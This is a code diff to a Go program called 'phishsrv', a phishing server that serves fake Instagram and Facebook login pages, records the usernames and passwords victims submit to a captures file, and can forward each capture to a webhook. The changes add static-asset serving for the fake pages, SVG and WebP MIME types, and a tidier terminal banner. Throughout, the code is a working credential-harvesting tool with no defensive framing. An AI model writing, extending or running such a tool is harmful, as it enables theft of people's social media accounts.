@@ -8,6 +8,7 @@ import (
 	"fmt"
 	"io"
 	"log"
+	"mime"
 	"net/http"
 	"os"
 	"path/filepath"
@@ -39,15 +40,30 @@ const (
 )
 
 var (
-	port     = flag.String("port", "8080", "listen port")
-	outFile  = flag.String("out", "captures.jsonl", "append captures here")
-	tplPath  = flag.String("tpl", "templates/login.html", "instagram login page template")
-	tplFB    = flag.String("tplfb", "templates/fb.html", "facebook login page template")
-	redirect = flag.String("redirect", "", "url to send user after capture (optional)")
-	webhook  = flag.String("webhook", "", "POST each capture as JSON here (optional)")
-	tag      = flag.String("tag", "", "label to tag captures (optional)")
-	modeFlg  = flag.String("mode", "", "skip menu: ig | fb | both")
+	port      = flag.String("port", "8080", "listen port")
+	outFile   = flag.String("out", "captures.jsonl", "append captures here")
+	tplPath   = flag.String("tpl", "templates/login.html", "instagram login page template")
+	tplFB     = flag.String("tplfb", "templates/fb.html", "facebook login page template")
+	staticDir = flag.String("static", "static", "static assets dir (served at /static/)")
+	redirect  = flag.String("redirect", "", "url to send user after capture (optional)")
+	webhook   = flag.String("webhook", "", "POST each capture as JSON here (optional)")
+	tag       = flag.String("tag", "", "label to tag captures (optional)")
+	modeFlg   = flag.String("mode", "", "skip menu: ig | fb | both")
 )
+
+const boxW = 44
+
+func boxTop() {
+	fmt.Printf("%s╔%s╗%s\n", cCyan, strings.Repeat("═", boxW), cReset)
+}
+
+func boxMid(content, color string) {
+	fmt.Printf("%s║%s%s%-*s%s%s║%s\n", cCyan, cReset, color, boxW, content, cReset, cCyan, cReset)
+}
+
+func boxBot() {
+	fmt.Printf("%s╚%s╝%s\n", cCyan, strings.Repeat("═", boxW), cReset)
+}
 
 func main() {
 	flag.Parse()
@@ -118,6 +134,17 @@ func main() {
 		mux.HandleFunc("/fb", serveHTML(fbTpl))
 	}
 
+	// ---- static assets ----
+	fileServer := http.FileServer(http.Dir(*staticDir))
+	mux.Handle("/static/", http.StripPrefix("/static/", http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		// directory listing block — /static/ aur /static/sub/ → 404
+		if r.URL.Path == "" || strings.HasSuffix(r.URL.Path, "/") {
+			http.NotFound(w, r)
+			return
+		}
+		fileServer.ServeHTTP(w, r)
+	})))
+
 	mux.HandleFunc("/login", func(w http.ResponseWriter, r *http.Request) {
 		if r.Method != http.MethodPost {
 			http.Redirect(w, r, "/", http.StatusFound)
@@ -157,19 +184,20 @@ func main() {
 
 	// ---- banner ----
 	fmt.Println()
-	fmt.Printf("%s╔══════════════════════════════════════════════╗%s\n", cCyan, cReset)
-	fmt.Printf("%s║%s  %sphishsrv%s  —  ready                          %s║%s\n", cCyan, cReset, cBold+cGreen, cReset, cCyan, cReset)
-	fmt.Printf("%s╚══════════════════════════════════════════════╝%s\n", cCyan, cReset)
+	boxTop()
+	boxMid("  phishsrv  —  ready", cBold+cGreen)
+	boxBot()
 	fmt.Printf("  %smode%s     : %s%s%s\n", cGray, cReset, cBold, modeLabel(mode), cReset)
 	fmt.Printf("  %slisten%s   : %shttp://0.0.0.0:%s%s\n", cGray, cReset, cCyan, *port, cReset)
 	if mode == "both" {
-		fmt.Printf("  %sIG%s       : /%s\n", cGray, cReset, cReset)
-		fmt.Printf("  %sFB%s       : /fb%s\n", cGray, cReset, cReset)
+		fmt.Printf("  %sIG%s       : /\n", cGray, cReset)
+		fmt.Printf("  %sFB%s       : /fb\n", cGray, cReset)
 	} else if mode == "ig" {
-		fmt.Printf("  %sIG%s       : /%s\n", cGray, cReset, cReset)
+		fmt.Printf("  %sIG%s       : /\n", cGray, cReset)
 	} else {
-		fmt.Printf("  %sFB%s       : /%s\n", cGray, cReset, cReset)
+		fmt.Printf("  %sFB%s       : /\n", cGray, cReset)
 	}
+	fmt.Printf("  %sstatic%s   : /static/  →  %s%s%s\n", cGray, cReset, cCyan, *staticDir, cReset)
 	fmt.Printf("  %sout%s      : %s%s%s\n", cGray, cReset, cYellow, *outFile, cReset)
 	if *webhook != "" {
 		fmt.Printf("  %swebhook%s  : %s%s%s\n", cGray, cReset, cMag, *webhook, cReset)
@@ -190,11 +218,11 @@ func promptMode() string {
 	reader := bufio.NewReader(os.Stdin)
 
 	fmt.Println()
-	fmt.Printf("%s╔══════════════════════════════════════════════╗%s\n", cCyan, cReset)
-	fmt.Printf("%s║%s  %sphishsrv%s  —  choose a page               %s║%s\n", cCyan, cReset, cBold+cGreen, cReset, cCyan, cReset)
-	fmt.Printf("%s╚══════════════════════════════════════════════╝%s\n", cCyan, cReset)
+	boxTop()
+	boxMid("  phishsrv  —  choose a page", cBold+cGreen)
+	boxBot()
 	fmt.Println()
-	fmt.Printf("  %s[1]%s  %sInstagram%s   %s(dark login)%s\n", cYellow, cReset, cBold, cReset, cGray, cReset)
+	fmt.Printf("  %s[1]%s  %sInstagram%s   %s(light login)%s\n", cYellow, cReset, cBold, cReset, cGray, cReset)
 	fmt.Printf("  %s[2]%s  %sFacebook%s    %s(light login)%s\n", cYellow, cReset, cBold, cReset, cGray, cReset)
 	fmt.Printf("  %s[3]%s  %sBoth%s        %s(IG on /, FB on /fb)%s\n", cYellow, cReset, cBold, cReset, cGray, cReset)
 	fmt.Println()
@@ -304,7 +332,14 @@ func truncate(s string, n int) string {
 }
 
 func init() {
+	// SVG browser me <img> se render ho iske liye correct MIME zaroori hai
+	_ = mime.AddExtensionType(".svg", "image/svg+xml")
+	_ = mime.AddExtensionType(".webp", "image/webp")
+
 	if d := filepath.Dir(*tplPath); d != "" && d != "." {
 		_ = os.MkdirAll(d, 0755)
+	}
+	if *staticDir != "" {
+		_ = os.MkdirAll(*staticDir, 0755)
 	}
 }
